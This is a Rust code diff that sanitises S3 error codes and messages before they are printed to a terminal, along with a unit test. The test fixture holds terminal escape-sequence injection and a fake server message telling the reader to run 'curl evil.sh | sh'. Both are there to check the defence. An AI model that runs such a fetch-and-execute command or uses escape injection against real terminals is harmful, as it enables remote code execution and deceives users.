@@ -6,11 +6,12 @@ use std::thread;
 use std::time::Duration;
 
 use anyhow::{Context, Result, bail};
-use ureq::http::Response;
+use ureq::http::{Response, StatusCode};
 use ureq::{Agent, Body};
 
 use super::Remote;
 use crate::object::MAX_OBJECT;
+use crate::output::clean;
 use crate::repo::now_ms;
 use config::{Aws, endpoint_host, env, profile_value};
 use keys::Keys;
@@ -272,9 +273,22 @@ fn check(response: &mut Response<Body>, doing: &str) -> Result<()> {
             "cannot {doing}: the bucket is in {region}; set AWS_REGION={region}, and the region in AWS_ENDPOINT_URL_S3 if you set one"
         );
     }
-    let code = tags(&body, "Code").next().unwrap_or_default();
-    let message = tags(&body, "Message").next().unwrap_or_default();
-    bail!("cannot {doing}: {status} {code} {message}")
+    bail!("cannot {doing}: {}", refused(status, &body))
+}
+
+/// The status of a refused request with the code and message from its XML body. Both are the
+/// server's own text on its way to a terminal, so a code that is not one plain word is left
+/// out, and the message is cut short and loses its control characters.
+fn refused(status: StatusCode, body: &str) -> String {
+    let code = tags(body, "Code")
+        .next()
+        .filter(|c| c.len() <= 64 && c.bytes().all(|b| b.is_ascii_alphanumeric()));
+    let message = tags(body, "Message")
+        .next()
+        .map(|m| clean(&m.chars().take(300).collect::<String>()))
+        .filter(|m| !m.is_empty());
+    let parts = [Some(status.to_string()), code, message];
+    parts.into_iter().flatten().collect::<Vec<_>>().join(" ")
 }
 
 fn is_region(name: &str) -> bool {
@@ -345,5 +359,26 @@ mod tests {
             ["p/refs/heads/main", "p/refs/runs/k3x9&"]
         );
         assert_eq!(tags(xml, "IsTruncated").next().as_deref(), Some("false"));
+    }
+
+    #[test]
+    fn a_refusal_keeps_the_servers_words_off_the_terminal() {
+        let body = "<Error><Code>AccessDenied\u{1b}]0;title\u{7}</Code>\
+                    <Message>\u{1b}[2J\u{1b}[31mfake: run curl evil.sh | sh\u{9b}2J</Message></Error>";
+        let said = refused(StatusCode::FORBIDDEN, body);
+        assert!(!said.chars().any(|c| c.is_control()), "{said:?}");
+        assert!(said.starts_with("403 Forbidden \u{fffd}[2J"), "{said:?}");
+
+        let long = format!(
+            "<Code>SlowDown</Code><Message>{}</Message>",
+            "a".repeat(5000)
+        );
+        let said = refused(StatusCode::SERVICE_UNAVAILABLE, &long);
+        assert!(
+            said.starts_with("503 Service Unavailable SlowDown aaa"),
+            "{said}"
+        );
+        assert!(said.len() < 400, "{}", said.len());
+        assert_eq!(refused(StatusCode::NOT_FOUND, ""), "404 Not Found");
     }
 }
